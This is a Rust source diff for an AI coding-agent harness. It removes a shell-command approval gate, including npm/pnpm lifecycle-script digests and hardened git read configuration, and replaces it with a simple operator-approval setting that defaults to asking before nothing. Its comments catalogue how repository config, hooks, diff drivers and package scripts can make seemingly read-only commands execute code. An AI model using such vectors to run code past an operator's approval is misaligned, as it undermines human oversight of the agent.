@@ -1,20 +1,16 @@
 //! The tool loop's parts (#298's integration): the `bash` tool, a call
-//! assembled from its streamed fragments, the gate's judgement turned into
-//! what runs, the allow set and the workspace store behind it, the `npm`
-//! and `pnpm` digests, git's aliases and free reads, and the receipt.
+//! assembled from its streamed fragments, what a regimen declares for the
+//! loop, the question that a session may ask before a call, and the receipt.
 //!
-//! [`super::session`] runs the loop: a step is a request (#29 D11), and on a
-//! call it asks [`Gate::judge`] what to do, runs what may run through the
-//! session's [`Confinement`], and writes one `tool_call` line per call. This
-//! module decides and builds; the session holds the lock, the clock and the
-//! log.
+//! [`super::session`] runs the loop: a step is a request (#29 D11), and each
+//! call that it makes runs through the session's [`Confinement`] and leaves
+//! one `tool_call` line. This module builds; the session holds the lock, the
+//! clock and the log.
 //!
-//! **What may run is [`super::shell_gate`]'s verdict**, read through
-//! `judge_argv` on the argv the drive would run, `bash -c <command>`. This
-//! module adds only what the module left to the integration (#298
-//! 5983544366): an alias pre-expanded from git's own config before judging
-//! ((f)), a free read run with git's configured programs off ((e)), and the
-//! digests an `npm` approval binds to (point 6), and a `pnpm` one (#482).
+//! **Nothing judges what a call does.** A session asks the operator before
+//! each command, each `write` and `edit`, and each call to a tool of an MCP
+//! server, or it asks before none of them ([`APPROVAL`]). The sandbox is what
+//! protects the machine.
 
 use std::collections::{BTreeMap, BTreeSet};
 use std::fmt::Write as _;
@@ -23,30 +19,24 @@ use std::process::Command;
 
 use crate::client::shape::{Message, ToolDefinition};
 use crate::client::vocabulary;
-use crate::digest::sha256_hex;
 use crate::formats::log;
 use crate::formats::record::json::{self, Value};
 use crate::formats::regimen::{self, Regimen};
-use crate::formats::shell::{self, Word};
 use crate::isolation::{Confinement, Policy};
 
 use super::output::OutputCap;
-use super::shell_gate::{self, Approval, Denylist, Judgement, Scope, Segment, Shape, Verdict, Why};
+use super::standard::Replaced;
 
 /// The one tool the loop runs.
 pub const BASH: &str = "bash";
 
 levers! {
-    /// The regimen key whose presence says the session runs commands: the
-    /// pre-seeded session allow set, a list of command lines, empty for a
-    /// session whose approval trace is the measurement (#29 5981447912; Q2's
-    /// key).
-    pub ALLOWED_COMMANDS = "allowed_commands";
-
-    /// The regimen key for the approval lever's state: `"none"` turns
-    /// approvals off -- every command runs with no gate decision and no prompt,
-    /// under the regimen's isolation -- and needs no `allowed_commands`. Absent,
-    /// the gate decides as it always has.
+    /// Whether the session asks the operator before the model does something.
+    /// `"ask"` waits for their yes before each command, each `write` and `edit`,
+    /// and each call to a tool of an MCP server, until they say yes to
+    /// everything. `"none"`, the default, asks before nothing. `serve
+    /// --approval` beats it. A regimen that says either runs the model's
+    /// commands, and `serve` needs a `--worktree` with it.
     pub APPROVAL = "approval";
 
     /// The regimen key for reading a tool call the model writes as text (#560):
@@ -54,10 +44,6 @@ levers! {
     /// `"off"`, the default, reads such a turn as an answer, as Pi and
     /// `OpenCode` 2 do (`docs/harness-baseline.md`).
     pub TOOL_CALL_TEXT_FALLBACK = "tool_call_text_fallback";
-
-    /// The regimen's stance, a sentence carried into the receipt (#29
-    /// 5981606817).
-    pub APPROVAL_POLICY = "approval_policy";
 
     /// The table of limits on the tool loop. Its `max_steps` is the most steps
     /// one turn may take.
@@ -80,16 +66,11 @@ levers! {
     pub TOOL_OUTPUT = "tool_output";
 }
 
-/// What the receipt says of dependencies' lifecycle scripts: not gated
-/// (#298 5981578399 point 6).
-pub const LIFECYCLE_SCRIPTS: &str = "unguarded";
-
-/// The config a free git read runs under: no fsmonitor hook, no pager, no
-/// signature check (`gpg.program`), no external diff (#298 5983544366 (e);
-/// review round 1, finding 2), no hook -- a read that refreshes the index
-/// rewrites it and runs `post-index-change` (review round 3, finding 1).
-/// Global options, so they come before the subcommand.
-pub const GIT_FREE_CONFIG: &[&str] = &[
+/// What the drive's own git reads run under: no fsmonitor hook, no pager, no
+/// signature check (`gpg.program`), no external diff, and no hook, since a read
+/// that refreshes the index rewrites it and runs `post-index-change`. Global
+/// options, so they come before the subcommand.
+pub const GIT_CONFIG: &[&str] = &[
     "-c",
     "core.fsmonitor=",
     "-c",
@@ -98,8 +79,6 @@ pub const GIT_FREE_CONFIG: &[&str] = &[
     "core.hooksPath=/dev/null",
     "-c",
     "log.showSignature=false",
-    // An empty program, not "none": safe only with `--no-ext-diff`, which
-    // every free read of `GIT_DIFFING` carries (round 3, finding 9).
     "-c",
     "diff.external=",
     "-c",
@@ -108,60 +87,6 @@ pub const GIT_FREE_CONFIG: &[&str] = &[
     "core.attributesFile=/dev/null",
     "-c",
     "diff.ignoreSubmodules=all",
-];
-
-/// The environment a free git read is run with, through `env`: a partial
-/// clone's missing object is not fetched, which would run a transport --
-/// `ssh` among them (measured on git 2.50.1: `log -p` in a blobless clone
-/// fetches; with this set it refuses).
-///
-/// And no attributes but the repository's own `info/attributes`, which
-/// [`Gate::judge`] requires empty: the tree's `.gitattributes` is read from
-/// the empty tree (`GIT_ATTR_SOURCE`), the system's not at all, and
-/// `core.attributesFile` is `/dev/null` -- so no attribute names a filter
-/// or a diff driver for the repository's config to run (review round 2,
-/// finding 1(a); measured on git 2.50.1).
-pub const GIT_FREE_ENV: &[&str] = &[
-    "GIT_NO_LAZY_FETCH=1",
-    "GIT_ATTR_SOURCE=4b825dc642cb6eb9a060e54bf8d69288fbee4904",
-    "GIT_ATTR_NOSYSTEM=1",
-];
-
-/// The diff options a free read of these subcommands runs with: no external
-/// diff, no textconv. git reads them after the subcommand -- before it they
-/// are `unknown option` -- and only these three take them.
-pub const GIT_DIFFING: &[&str] = &["diff", "log", "show"];
-
-/// See [`GIT_DIFFING`].
-pub const GIT_NO_PROGRAMS: &[&str] = &["--no-ext-diff", "--no-textconv"];
-
-/// The free reads that take `--ignore-submodules`, and the word they run
-/// with: on the command line it beats a per-submodule `ignore` from
-/// `.gitmodules` -- a tracked file -- or the config, which
-/// `diff.ignoreSubmodules` does not (review round 3, finding 3; measured on
-/// git 2.50.1). It goes right after the subcommand, not after the model's
-/// words, where an option taking a value (`-S`) could swallow it; a later
-/// submodule option of the model's own is never free
-/// ([`shell_gate::git_is_free`]), so nothing after it overrides it.
-pub const GIT_SUBMODULE_READS: &[&str] = &["status", "diff", "log", "show"];
-
-/// See [`GIT_SUBMODULE_READS`].
-pub const GIT_NO_SUBMODULES: &str = "--ignore-submodules=all";
-
-/// The `npm` lifecycle scripts `npm install` and `npm ci` run from the
-/// workspace's own `package.json`, whose text an install approval binds to:
-/// npm 11.17.0's own `docs/content/using-npm/scripts.md` ("Life Cycle
-/// Operation Order", `npm install` and `npm ci`), plus `dependencies`, which
-/// it runs whenever `node_modules` changes.
-pub const LIFECYCLE: &[&str] = &[
-    "preinstall",
-    "install",
-    "postinstall",
-    "prepublish",
-    "preprepare",
-    "prepare",
-    "postprepare",
-    "dependencies",
 ];
 
 /// The `bash` tool's description (#558), by the harness vote: where Pi and
@@ -575,627 +500,8 @@ pub fn argv_of(command: &str) -> Vec<String> {
     vec![BASH.to_owned(), "-c".to_owned(), command.to_owned()]
 }
 
-vocabulary! {
-    /// Where an allow-set entry came from, as the receipt names it.
-    Origin {
-        /// The regimen's `allowed_commands`.
-        Regimen => "regimen",
-        /// The workspace store, decided in an earlier session.
-        Store => "store",
-        /// An operator's decision in this session.
-        Operator => "operator",
-    }
-}
-
-/// One standing approval in force: a shape, and for an `npm` script or
-/// install the digest it binds to.
-#[derive(Debug, Clone, PartialEq, Eq)]
-pub struct Entry {
-    /// What it covers.
-    pub shape: Shape,
-    /// The sha256 an `npm run` or `npm install` approval binds to.
-    pub digest: Option<String>,
-    /// `session`, `workspace` or `preseeded`.
-    pub scope: Scope,
-    /// Where it came from.
-    pub origin: Origin,
-    /// When an operator decided it, on the log's clock; `None` for a
-    /// pre-seed.
-    pub decided_at: Option<u64>,
-    /// Why the call it was decided for prompted; `None` for a pre-seed.
-    pub why: Option<String>,
-    /// When a workspace approval was kept, wall-clock milliseconds since
-    /// the Unix epoch: the store's `approved_unix_ms`. `None` for any other.
-    pub approved_unix_ms: Option<u64>,
-}
-
-/// The log's word for a scope.
-#[must_use]
-pub fn scope_tag(scope: Scope) -> log::ApprovalScope {
-    match scope {
-        Scope::Once => log::ApprovalScope::Once,
-        Scope::Session => log::ApprovalScope::Session,
-        Scope::Workspace => log::ApprovalScope::Workspace,
-        Scope::Preseeded => log::ApprovalScope::Preseeded,
-    }
-}
-
-/// The `why` word for a prompting segment: the gate module's own three.
-#[must_use]
-pub fn why_word(why: &Why) -> &'static str {
-    match why {
-        Why::Unparsable(_) => "unparsable",
-        Why::Dynamic(_) => "dynamic",
-        Why::NotApproved => "not_approved",
-    }
-}
-
-/// What a standing `npm` or `pnpm` approval binds to, by its shape. A shape
-/// that is neither is a package-manager command no standing approval
-/// covers.
-#[derive(Debug, Clone, Copy, PartialEq, Eq)]
-enum Bound {
-    /// `npm run <x>`, `npm test` and the like: the text of the scripts npm
-    /// runs for it.
-    Script,
-    /// `npm install` or `npm ci`: the workspace's own lifecycle scripts.
-    Lifecycle,
-}
-
-/// The one spelling of `run` a standing approval covers (review round 2,
-/// finding 2: an alias or an abbreviation -- `run-s`, `rum` -- prompts every
-/// time, `once` still answering it). pnpm's is the same word.
-const NPM_RUN: &str = "run";
-
-/// npm's commands that run a script of their own name, each by its one
-/// spelling, and the scripts it runs. `restart` runs `restart` if there is
-/// one and `stop` then `start` if not, so it binds to all three. pnpm's are
-/// the same words over the same scripts (pnpm 11.21.0, measured: `pnpm
-/// restart` runs `stop`, `restart` and `start`, each with its `pre` and
-/// `post`; `pnpm stop` runs `scripts.stop`).
-const NPM_NAMED: &[(&str, &[&str])] = &[
-    ("test", &["test"]),
-    ("start", &["start"]),
-    ("stop", &["stop"]),
-    ("restart", &["restart", "stop", "start"]),
-];
-
-/// What an install subcommand may carry under a standing approval.
-#[derive(Debug, Clone, Copy, PartialEq, Eq)]
-enum Carries {
-    /// Nothing: the bare command.
-    Nothing,
-    /// Nothing, or plain package names ([`plain_package`]).
-    PlainPackages,
-}
-
-/// The `pnpm` lifecycle scripts `pnpm install` runs from the workspace's
-/// own `package.json`: pnpm 11.21.0's `dist/pnpm.mjs`, `DEV_PREINSTALL`
-/// (`pnpm:devPreinstall`, run before any dependency is installed) and the
-/// importer stages `runLifecycleHooksConcurrently` runs.
-pub const PNPM_LIFECYCLE: &[&str] = &[
-    "pnpm:devPreinstall",
-    "preinstall",
-    "install",
-    "postinstall",
-    "preprepare",
-    "prepare",
-    "postprepare",
-];
-
-/// A package manager whose standing approvals bind to digests (#482): the
-/// words and files in which pnpm differs from npm. Everything else -- `run`
-/// and [`NPM_NAMED`], the program exactly as written, no option word, no
-/// environment prefix, a `package.json` read or failed closed -- is one code
-/// path for both.
-#[derive(Debug)]
-struct Manager {
-    /// The program, exactly: never a path to one.
-    program: &'static str,
-    /// The install subcommands a standing approval covers, each by its one
-    /// spelling, and what it may carry.
-    installs: &'static [(&'static str, Carries)],
-    /// The workspace's own scripts an install runs.
-    lifecycle: &'static [&'static str],
-    /// The files, beyond [`npm_files`], that every digest holds: what the
-    /// manager reads as configuration or runs as code in the worktree.
-    files: &'static [&'static str],
-    /// The `package.json` fields every digest holds, beside the scripts.
-    fields: &'static [&'static str],
-    /// Whether a script it runs may install first: then a script's digest
-    /// also holds what the install runs.
-    installs_before_run: bool,
-    /// The manifests it reads in place of an absent `package.json`, which
-    /// no digest reads: while one is there, none of its commands is standing.
-    manifests: &'static [&'static str],
-    /// The config files searched for [`Manager::unbound`].
-    config: &'static [&'static str],
-    /// Words that, in a [`Manager::config`] file or a [`Manager::fields`]
-    /// value, name code it loads that no digest holds: while one is there,
-    /// none of its commands is standing. Lower-case, matched in any case.
-    unbound: &'static [&'static str],
-}
-
-/// npm: `install` bare or with plain package names, `ci` bare.
-const NPM: Manager = Manager {
-    program: "npm",
-    installs: &[
-        ("install", Carries::PlainPackages),
-        ("ci", Carries::Nothing),
-    ],
-    lifecycle: LIFECYCLE,
-    files: &[],
-    fields: &[],
-    installs_before_run: false,
-    manifests: &[],
-    config: &[],
-    unbound: &[],
-};
-
-/// pnpm 11.21.0: `install` and `i` bare (pnpm adds a package with `add`),
-/// its manifest `package.json`, else `package.json5`, else `package.yaml`
-/// (`MANIFEST_BASE_NAMES`); a pnpmfile a setting names (`pnpmfile`,
-/// `globalPnpmfile`) or a `configDependencies` plugin brings is loaded for
-/// every command (`installConfigDepsAndLoadHooks`), and is in no digest
-/// (#484's review round 1, findings 1 and 2: fail closed).
-///
-/// `add` with plain package names. A hook in `.pnpmfile.mjs`, or else
-/// `.pnpmfile.cjs`, runs JS; `pnpm-workspace.yaml` holds pnpm's settings
-/// (`allowBuilds`, `onlyBuiltDependencies`, `scriptShell`,
-/// `verifyDepsBeforeRun`, …); `package.json`'s `packageManager` and
-/// `devEngines` pick the pnpm that runs (it downloads and switches), and
-/// its `pnpm` field holds settings. `verifyDepsBeforeRun` defaults to
-/// `install`, so a script may install first.
-const PNPM: Manager = Manager {
-    program: "pnpm",
-    installs: &[
-        ("install", Carries::Nothing),
-        ("i", Carries::Nothing),
-        ("add", Carries::PlainPackages),
-    ],
-    lifecycle: PNPM_LIFECYCLE,
-    files: &[".pnpmfile.cjs", ".pnpmfile.mjs", "pnpm-workspace.yaml"],
-    fields: &["packageManager", "devEngines", "pnpm"],
-    installs_before_run: true,
-    manifests: &["package.json5", "package.yaml"],
-    config: &["pnpm-workspace.yaml", ".npmrc"],
-    unbound: &["pnpmfile", "configdependencies"],
-};
-
-/// The package managers whose approvals bind to digests.
-const MANAGERS: &[Manager] = &[NPM, PNPM];
-
-/// Other names a manager answers to, which no standing approval covers:
-/// `pn`, pnpm 11.21.0's alias of `pnpm`.
-const MANAGER_ALIASES: &[&str] = &["pn"];
-
-/// The manager a shape's program names: the program, or a pnpm a runner
-/// pinned (`pnpm@11.20.0`, [`shell_gate::package_of`]).
-fn manager(program: &str) -> Option<&'static Manager> {
-    let program = shell_gate::package_of(program);
-    MANAGERS.iter().find(|manager| manager.program == program)
-}
-
-/// A simple command's manager and its words from the program on: the
-/// program exactly as written, or a pnpm run through a runner that can be
-/// shaped as its own ([`shell_gate::through`], #484's ruling).
-fn manager_words(words: &[Word]) -> Option<(&'static Manager, &[Word])> {
-    // `npm exec pnpm …` is pnpm's, not npm's.
-    if let Some(through) = shell_gate::through(words) {
-        return Some((manager(through.package)?, through.words)).filter(|_| through.plain);
-    }
-    let first = words.first().filter(|w| w.literal)?;
-    let manager = MANAGERS.iter().find(|m| m.program == first.text)?;
-    Some((manager, words))
-}
-
-/// Whether `program` is a package manager: then a command of it that is
-/// not [`Bound`] is covered by no standing approval.
-fn manages(program: &str) -> bool {
-    manager(program).is_some() || MANAGER_ALIASES.contains(&program)
-}
-
-fn bound(shape: &Shape) -> Option<Bound> {
-    let manager = manager(&shape.program)?;
-    let subcommand = shape.subcommand.as_deref()?;
-    if subcommand == NPM_RUN || NPM_NAMED.iter().any(|(name, _)| *name == subcommand) {
-        Some(Bound::Script)
-    } else if manager.installs.iter().any(|(name, _)| *name == subcommand) {
-        Some(Bound::Lifecycle)
-    } else {
-        None
-    }
-}
-
-/// The worktree's `package.json`, read: the whole value and its `scripts`
-/// table.
-struct Package {
-    whole: serde_json::Value,
-    scripts: serde_json::Map<String, serde_json::Value>,
-}
-
-/// `package.json` in `worktree`: empty when there is none, `scripts` empty
-/// when it has none; `None` when there is one this cannot read -- npm reads
-/// a byte-order mark or a lone surrogate escape that `serde_json` refuses,
-/// and every script would read as absent -- so no digest can be named and no
-/// npm command is standing (review round 3, finding 7).
-fn package_json(worktree: &Path) -> Option<Package> {
-    let bytes = match std::fs::read(worktree.join("package.json")) {
-        Ok(bytes) => bytes,
-        Err(why) if why.kind() == std::io::ErrorKind::NotFound => {
-            return Some(Package {
-                whole: serde_json::Value::Null,
-                scripts: serde_json::Map::new(),
-            });
-        }
-        Err(_) => return None,
-    };
-    let whole: serde_json::Value = serde_json::from_slice(&bytes).ok()?;
-    let scripts = match whole.get("scripts") {
-        None => serde_json::Map::new(),
-        Some(scripts) => scripts.as_object()?.clone(),
-    };
-    Some(Package { whole, scripts })
-}
-
-/// The script npm runs in place of an absent `start`, and the file it
-/// runs: `node server.js` when `server.js` exists (npm 11.17.0's
-/// `docs/content/commands/npm-start.md`; pnpm 11.21.0 the same, measured).
-/// A `start` or `restart` digest holds that file's bytes (review round 3,
-/// finding 5).
-const NPM_DEFAULT_START: (&str, &str) = ("start", "server.js");
-
-/// `name`'s line in a digest: its sha256 in `worktree`, or `absent`.
-fn file_line(text: &mut String, worktree: &Path, name: &str) {
-    let digest = std::fs::read(worktree.join(name))
-        .map_or_else(|_| "absent".to_owned(), |bytes| sha256_hex(&bytes));
-    let _ = writeln!(text, "{name} {digest}");
-}
-
-/// The lines every npm digest opens with: the sha256 of each file in the
-/// worktree that changes what npm runs without being a script -- `.npmrc`
-/// (`script-shell`, `node-options`, …) and `binding.gyp` (an install's
-/// default `node-gyp rebuild`) -- or `absent` (review round 2, finding 2).
-fn npm_files(worktree: &Path) -> String {
-    let mut text = String::new();
-    for name in [".npmrc", "binding.gyp"] {
-        file_line(&mut text, worktree, name);
-    }
-    text
-}
-
-/// The worktree's `package.json` as `manager` reads it: `None` when it
-/// cannot be read ([`package_json`]), when `package.json` is absent and one
-/// of the manager's other [`Manager::manifests`] is there, or when a
-/// [`Manager::config`] file or a [`Manager::fields`] value mentions an
-/// [`Manager::unbound`] word -- or a config file cannot be read.
-fn manager_package(manager: &Manager, worktree: &Path) -> Option<Package> {
-    let package = package_json(worktree)?;
-    let absent = |name: &str| {
-        std::fs::symlink_metadata(worktree.join(name))
-            .is_err_and(|why| why.kind() == std::io::ErrorKind::NotFound)
-    };
-    if absent("package.json") && manager.manifests.iter().any(|name| !absent(name)) {
-        return None;
-    }
-    let mentions = |text: &str| {
-        let text = text.to_ascii_lowercase();
-        manager.unbound.iter().any(|word| text.contains(word))
-    };
-    for name in manager.config {
-        match std::fs::read(worktree.join(name)) {
-            Ok(bytes) if mentions(&String::from_utf8_lossy(&bytes)) => return None,
-            Err(why) if why.kind() != std::io::ErrorKind::NotFound => return None,
-            _ => {}
-        }
-    }
-    let unbound_field = manager.fields.iter().any(|field| {
-        package
-            .whole
-            .get(*field)
-            .is_some_and(|value| mentions(&value.to_string()))
-    });
-    (!unbound_field).then_some(package)
-}
-
-/// The lines every digest of `manager` opens with: [`npm_files`] (pnpm
-/// reads `.npmrc` too), then its own [`Manager::files`], then its
-/// [`Manager::fields`], each `name=json` or `name` alone where absent.
-fn manager_files(manager: &Manager, worktree: &Path, package: &Package) -> String {
-    let mut text = npm_files(worktree);
-    for name in manager.files {
-        file_line(&mut text, worktree, name);
-    }
-    for field in manager.fields {
-        match package.whole.get(*field) {
-            Some(value) => {
-                let _ = writeln!(text, "{field}={value}");
-            }
-            None => {
-                let _ = writeln!(text, "{field}");
-            }
-        }
-    }
-    text
-}
-
-/// One line per script of `names` in `scripts`, `name=text`, or `name` alone
-/// where it is absent -- so a script that appears later is a change.
-fn script_lines<'a>(
-    text: &mut String,
-    scripts: &serde_json::Map<String, serde_json::Value>,
-    names: impl IntoIterator<Item = &'a str>,
-) {
-    for name in names {
-        match scripts.get(name).and_then(serde_json::Value::as_str) {
-            Some(script) => {
-                let _ = writeln!(text, "{name}={script}");
-            }
-            None => {
-                let _ = writeln!(text, "{name}");
-            }
-        }
-    }
-}
-
-/// The sha256 of the scripts `names` `manager` runs in the worktree's
-/// `package.json`, each with the `pre` and `post` scripts it runs around it,
-/// after [`manager_files`], for `start` after [`NPM_DEFAULT_START`]'s file,
-/// and, for a manager that may install first, followed by its lifecycle
-/// scripts. `None` when the `package.json` cannot be read.
-fn manager_scripts_digest(manager: &Manager, worktree: &Path, names: &[&str]) -> Option<String> {
-    let package = manager_package(manager, worktree)?;
-    let mut text = manager_files(manager, worktree, &package);
-    let (start, server) = NPM_DEFAULT_START;
-    if names.contains(&start) {
-        file_line(&mut text, worktree, server);
-    }
-    for name in names {
-        let each = [
-            format!("pre{name}"),
-            (*name).to_owned(),
-            format!("post{name}"),
-        ];
-        script_lines(&mut text, &package.scripts, each.iter().map(String::as_str));
-    }
-    if manager.installs_before_run {
-        script_lines(
-            &mut text,
-            &package.scripts,
-            manager.lifecycle.iter().copied(),
-        );
-    }
-    Some(sha256_hex(text.as_bytes()))
-}
-
-/// The sha256 an install of `manager` binds to: [`manager_files`], then the
-/// workspace's own lifecycle scripts, one per line in its order. Dependencies'
-/// scripts are not in it: the receipt says they are [`LIFECYCLE_SCRIPTS`].
-/// `None` when the `package.json` cannot be read.
-fn manager_lifecycle_digest(manager: &Manager, worktree: &Path) -> Option<String> {
-    let package = manager_package(manager, worktree)?;
-    let mut text = manager_files(manager, worktree, &package);
-    script_lines(
-        &mut text,
-        &package.scripts,
-        manager.lifecycle.iter().copied(),
-    );
-    Some(sha256_hex(text.as_bytes()))
-}
-
-/// The sha256 of the npm scripts `names`: [`manager_scripts_digest`] for npm.
-#[must_use]
-pub fn scripts_digest(worktree: &Path, names: &[&str]) -> Option<String> {
-    manager_scripts_digest(&NPM, worktree, names)
-}
-
-/// The sha256 an `npm run <name>` approval binds to ([`scripts_digest`] of
-/// that one script).
-#[must_use]
-pub fn script_digest(worktree: &Path, name: &str) -> Option<String> {
-    scripts_digest(worktree, &[name])
-}
-
-/// The sha256 an `npm install` approval binds to: [`npm_files`], then the
-/// workspace's own lifecycle scripts, each `name=text` or `name` alone where
-/// absent, one per line in [`LIFECYCLE`]'s order.
-#[must_use]
-pub fn lifecycle_digest(worktree: &Path) -> Option<String> {
-    manager_lifecycle_digest(&NPM, worktree)
-}
-
-/// Whether `word` is a plain package name, as `npm install <name>` may
-/// carry under a standing approval: a name, a scope, a version -- no path,
-/// no URL, no protocol, no option.
-fn plain_package(word: &str) -> bool {
-    !word.is_empty()
-        // An option word is refused before this, once, for every form.
-        && !word.starts_with(['.', '/', '~'])
-        && !word.contains("..")
-        && word.chars().all(|c| {
-            c.is_ascii_lowercase()
-                || c.is_ascii_digit()
-                || ['-', '.', '_', '/', '@', '^', '~', '*'].contains(&c)
-        })
-}
-
-/// A line's direct package-manager commands: each script-running one's
-/// manager and scripts, in order, and each install's manager.
-type ManagerCommands = (Vec<(&'static Manager, Vec<String>)>, Vec<&'static Manager>);
-
-/// What a line's direct `npm` and `pnpm` commands run, when every one of
-/// them is a form a standing approval covers (review round 2, finding 2):
-/// `run <name>`, `test|start|stop|restart`, and the manager's
-/// [`Manager::installs`] -- the program exactly, never a path to one (review
-/// round 3, finding 6), with no option word anywhere and no environment
-/// prefix, which can choose what npm runs as `.npmrc` does (finding 4).
-/// The scripts of each script-running one, in order, and each install.
-/// `None` for any other such command on the line; the caller also compares
-/// the counts with the gate's segments, so one inside a wrapper is never
-/// standing.
-fn npm_commands(command: &str) -> Option<ManagerCommands> {
-    let list = shell::parse(command).ok()?;
-    let mut scripts = Vec::new();
-    let mut installs = Vec::new();
-    for simple in list.simple_commands() {
-        let Some((manager, words)) = manager_words(&simple.words) else {
-            continue;
-        };
-        if !simple.assignments.is_empty() {
-            return None;
-        }
-        if words.iter().any(|w| !w.literal || w.text.starts_with('-')) {
-            return None;
-        }
-        let rest: Vec<&str> = words[1..].iter().map(|w| w.text.as_str()).collect();
-        let installs_as = |sub: &str, packages: &[&str]| {
-            manager.installs.iter().any(|(name, carries)| {
-                *name == sub
-                    && (packages.is_empty()
-                        || (*carries == Carries::PlainPackages
-                            && packages.iter().all(|p| plain_package(p))))
-            })
-        };
-        match rest.as_slice() {
-            [run, name] if *run == NPM_RUN => scripts.push((manager, vec![(*name).to_owned()])),
-            [sub] if NPM_NAMED.iter().any(|(name, _)| name == sub) => {
-                let names = NPM_NAMED
-                    .iter()
-                    .find(|(name, _)| name == sub)
-                    .map_or(&[][..], |(_, names)| *names);
-                scripts.push((
-                    manager,
-                    names.iter().map(|name| (*name).to_owned()).collect(),
-                ));
-            }
-            [sub, packages @ ..] if installs_as(sub, packages) => installs.push(manager),
-            _ => return None,
-        }
-    }
-    Some((scripts, installs))
-}
-
-/// The digests a line's package-manager segments bind to: per script for a
-/// script-running one, per install the lifecycle digest of its manager.
-#[derive(Debug, Clone, Default)]
-struct Digests {
-    /// The digest of each direct script-running command, or `None` when the
-    /// line's script-running segments cannot all be named, and none can be
-    /// covered.
-    runs: Option<Vec<String>>,
-    /// The lifecycle digest of each install, or `None` when the line's
-    /// installs cannot all be read as the worktree's own.
-    lifecycle: Option<Vec<String>>,
-}
-
-impl Digests {
-    /// `npm_env` is whether the session passes an `npm_config_*` or
-    /// `pnpm_config_*` variable, which changes what npm or pnpm runs as
-    /// `.npmrc` does: then no such command is standing.
-    fn of(command: &str, segments: &[Segment], worktree: &Path, npm_env: bool) -> Self {
-        let count = |kind: Bound| {
-            segments
-                .iter()
-                .filter(|s| s.shape.as_ref().and_then(bound) == Some(kind))
-                .count()
-        };
-        let read = npm_commands(command).filter(|_| !npm_env);
-        let runs = read
-            .as_ref()
-            .filter(|(names, _)| names.len() == count(Bound::Script))
-            .and_then(|(names, _)| {
-                names
-                    .iter()
-                    .map(|(manager, each)| {
-                        let each: Vec<&str> = each.iter().map(String::as_str).collect();
-                        manager_scripts_digest(manager, worktree, &each)
-                    })
-                    .collect()
-            });
-        let lifecycle = read
-            .as_ref()
-            .filter(|(_, installs)| installs.len() == count(Bound::Lifecycle))
-            .and_then(|(_, installs)| {
-                installs
-                    .iter()
-                    .map(|manager| manager_lifecycle_digest(manager, worktree))
-                    .collect()
-            });
-        Self { runs, lifecycle }
-    }
-
-    /// The digests an entry for `shape` must hold to cover it: one per
-    /// script for a script-running `npm` or `pnpm`, one per install for an
-    /// install, none for any program that is no package manager. `None` when
-    /// they cannot be named, and for every other package-manager command: no
-    /// standing approval covers it.
-    fn wanted(&self, shape: &Shape) -> Option<Vec<Option<String>>> {
-        let all = |digests: &Option<Vec<String>>| {
-            digests
-                .as_ref()
-                .map(|digests| digests.iter().cloned().map(Some).collect())
-        };
-        match bound(shape) {
-            None if manages(&shape.program) => None,
-            None => Some(vec![None]),
-            Some(Bound::Lifecycle) => all(&self.lifecycle),
-            Some(Bound::Script) => all(&self.runs),
-        }
-    }
-}
-
-/// The prefixes of the environment variables npm and pnpm read as config:
-/// `npm_config_*`, and pnpm 11.21.0's `pnpm_config_*` (its config reader's
-/// `env.js`). Case-insensitive.
-const CONFIG_PREFIXES: &[&str] = &["npm_config_", "pnpm_config_"];
-
-/// The config variables a session may pass and keep npm and pnpm standing:
-/// npm's cache directory, which stores tarballs, and pnpm's store
-/// directory, which stores packages; neither chooses anything that runs.
-/// T1's regimen passes them by ruling (#301, 5981651636: the default five
-/// plus `npm_config_cache`; #484: plus `pnpm_config_store_dir`, which pnpm
-/// 11.21.0 reads, lower- or upper-case, where it ignores
-/// `npm_config_store_dir`). Exactly these spellings; every other config
-/// variable makes npm and pnpm non-standing.
-pub const NPM_CONFIG_EXCUSED: &[&str] = &[
-    "npm_config_cache",
-    "NPM_CONFIG_CACHE",
-    "pnpm_config_store_dir",
-    "PNPM_CONFIG_STORE_DIR",
-];
-
-/// The free reads that print commits, whose output a `gpg.*`, `format.pretty`
-/// or `pretty.*` key can make run `gpg.program`.
-const GIT_PRINTS_COMMITS: &[&str] = &["log", "show"];
-
-/// The config key `git branch` sorts by, as `git config --name-only`
-/// prints it.
-const GIT_BRANCH_SORT: &str = "branch.sort";
-
-/// The `git branch` options that print each branch's commit.
-const GIT_BRANCH_VERBOSE: &[&str] = &["-v", "-vv", "--verbose"];
-
-/// What a free read depends on in the repository, beyond its own argv.
-#[derive(Debug, Clone, PartialEq, Eq)]
-pub struct Repository {
-    /// Its `info/attributes` holds something: an attribute there can name a
-    /// filter or a diff driver, which no override reaches.
-    pub info_attributes: bool,
-    /// Its effective config has a `gpg.*`, `format.pretty` or `pretty.*`
-    /// key.
-    pub signing: bool,
-    /// Its effective config has a `branch.sort`, which `git branch` sorts
-    /// by -- a `signature` key runs `gpg.program` -- and which a `-c`
-    /// override does not replace: the key is multi-valued (review round 3,
-    /// finding 2; measured on git 2.50.1).
-    pub branch_sort: bool,
-}
-
-/// Reads [`Repository`] for a worktree, or nothing when it cannot be read.
-pub type RepositoryReader = fn(&Path) -> Option<Repository>;
-
 /// git, read-only, in `worktree` with nothing but `PATH` and `HOME` and
-/// the free read's own overrides.
+/// [`GIT_CONFIG`].
 pub(crate) fn git_reading(worktree: &Path, args: &[&str]) -> Option<std::process::Output> {
     let mut command = Command::new("git");
     command.env_clear();
@@ -1204,433 +510,17 @@ pub(crate) fn git_reading(worktree: &Path, args: &[&str]) -> Option<std::process
             command.env(key, value);
         }
     }
-    command
-        .args(GIT_FREE_CONFIG)
-        .args(args)
-        .current_dir(worktree);
+    command.args(GIT_CONFIG).args(args).current_dir(worktree);
     crate::isolation::said_by(&mut command).ok()
 }
 
-/// git's own reading of what a free read depends on in `worktree`:
-/// `rev-parse --git-path info/attributes`, and `config --includes
-/// --name-only --get-regexp` for the signing, format and branch-sort keys,
-/// includes followed. `None` when either cannot be read.
-#[must_use]
-pub fn git_repository(worktree: &Path) -> Option<Repository> {
-    let path = git_reading(worktree, &["rev-parse", "--git-path", "info/attributes"])?;
-    if !path.status.success() {
-        return None;
-    }
-    let path = String::from_utf8(path.stdout).ok()?;
-    let path = worktree.join(path.trim_end_matches('\n'));
-    let info_attributes = std::fs::read_to_string(&path)
-        .map(|text| !text.trim().is_empty())
-        .or_else(|why| {
-            if why.kind() == std::io::ErrorKind::NotFound {
-                Ok(false)
-            } else {
-                Err(why)
-            }
-        })
-        .ok()?;
-    let keys = git_reading(
-        worktree,
-        &[
-            "config",
-            "--includes",
-            "--name-only",
